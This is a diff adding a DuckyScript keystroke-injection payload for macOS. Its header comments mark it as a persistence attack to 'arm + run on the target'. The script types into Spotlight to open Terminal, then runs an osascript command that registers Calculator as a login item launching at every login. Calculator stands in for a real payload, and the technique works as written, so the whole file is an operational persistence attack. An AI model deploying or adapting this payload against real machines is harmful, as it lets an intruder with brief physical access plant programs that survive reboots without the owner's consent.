@@ -1,0 +1,12 @@
+REM TITLE: Adds Calculator as a login item that opens at every login
+REM OS: macOS
+REM RISK: medium - adds persistence
+REM REQUIRES: macOS Terminal
+REM USAGE: arm + run on the target
+DELAY 600
+GUI SPACE
+DELAY 900
+STRING terminal
+ENTER
+DELAY 1600
+STRINGLN osascript -e 'tell application "System Events" to make login item at end with properties {path:"/System/Applications/Calculator.app", hidden:false}'
